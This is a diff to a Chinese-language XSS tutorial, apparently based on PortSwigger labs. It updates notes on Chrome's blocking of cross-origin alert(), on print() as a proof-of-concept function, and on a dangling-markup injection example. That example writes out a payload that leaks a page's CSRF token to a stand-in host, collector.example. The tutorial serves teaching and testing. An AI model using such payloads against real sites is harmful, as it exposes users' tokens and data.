@@ -105,7 +105,7 @@ Host: lab.example.local
 
 服务端直接返回：
 
-```html
+```http
 HTTP/1.1 200 OK
 Content-Type: text/html; charset=utf-8
 
@@ -142,7 +142,7 @@ DOM 型 XSS 的根源不在服务端模板拼接，而在**客户端 JavaScript 
 
 长期以来，业界最常用的无害验证函数是 `alert(1)` 或 `alert(document.domain)`（后者还能顺便确认脚本执行的精确源域名）。但 PortSwigger 在本专题专门强调了一个许多旧教材未曾更新的浏览器安全变更：
 
-- **Chrome 92+ 的跨源 `iframe` 弹窗限制（2021 年 7 月起）**：现代 Chromium 内核为了防止第三方广告或恶意嵌入页滥用阻塞式弹窗，**禁止跨源 `iframe` 内部调用 `alert()`、`confirm()` 和 `prompt()`**。如果测试场景涉及跨源框架嵌页触发 XSS，在 Chrome 中调用 `alert()` 会被浏览器静默忽略，并在 Console 输出 `Ignored call to 'alert()'. The document is sandboxed...` 或跨源拦截警告。
+- **Chrome 92+ 的跨源 `iframe` 弹窗限制（2021 年 7 月起）**：现代 Chromium 内核为了防止第三方广告或恶意嵌入页滥用阻塞式弹窗，**禁止跨源 `iframe` 内部调用 `alert()`、`confirm()` 和 `prompt()`**。如果测试场景涉及跨源框架嵌页触发 XSS，在 Chrome 中调用 `alert()` 会被浏览器静默忽略，并在 Console 输出 `A different origin subframe tried to create a JavaScript dialog. This is no longer allowed and was blocked.` 拦截警告。
 - **推荐替代方案：`print()`**：浏览器打印对话框调用 `window.print()` 未受上述跨源弹窗封禁策略影响，且同样无害、易观测。因此 PortSwigger 官方靶场（后端模拟受害者采用 Headless Chrome）全面支持使用 `print()` 作为跨源场景下的标准 PoC 验证函数；在本地调试自身应用时，也可结合 `console.log('[XSS-POC]', origin)` 进行无阻塞取证。
 
 ---
@@ -347,21 +347,22 @@ CSP 通过 HTTP 响应头 `Content-Security-Policy` 告知浏览器“页面只�
 其核心原理基于 HTML 解析器处理**未闭合属性引号**时的贪婪行为：
 
 ```text
-原始正常页面片断：
+原始正常页面片段：
   <input type="text" name="user" value="[可控注入点]">
   <form action="/transfer" method="POST">
     <input type="hidden" name="csrf_token" value="9f8a7c6b5e4d">
   </form>
+  <a href='/logout'>退出</a>
 
 当可控点注入了未闭合单引号的 HTML 标签（教学机理示意）：
   "><img src='https://collector.example/log?leak=
 
 HTML 解析器拼接后的实际语法视角：
-  <input type="text" name="user" value="">
-  <img src='https://collector.example/log?leak=
-  ">
+  <input type="text" name="user" value=""><img src='https://collector.example/log?leak=">
   <form action="/transfer" method="POST">
-    <input type="hidden" name="csrf_token" value="9f8a7c6b5e4d'>   <-- 直到遇见下一个单引号才闭合！
+    <input type="hidden" name="csrf_token" value="9f8a7c6b5e4d">
+  </form>
+  <a href='/logout'>退出</a>   <-- 直到遇见 href=' 中的第一个单引号才闭合 src 属性，随后的 > 闭合 <img> 标签！
 ```
 
 可以看到，整个过程**完全没有执行任何一行 JavaScript**！HTML 解析器将 `src='` 之后直到页面下方下一个同类型单引号之间的全部原始 HTML 源码（包括隐藏表单里的 `csrf_token` 或敏感用户数据），统统吞并成了 `<img>` 标签的 URL 查询参数并尝试对外发起资源请求。
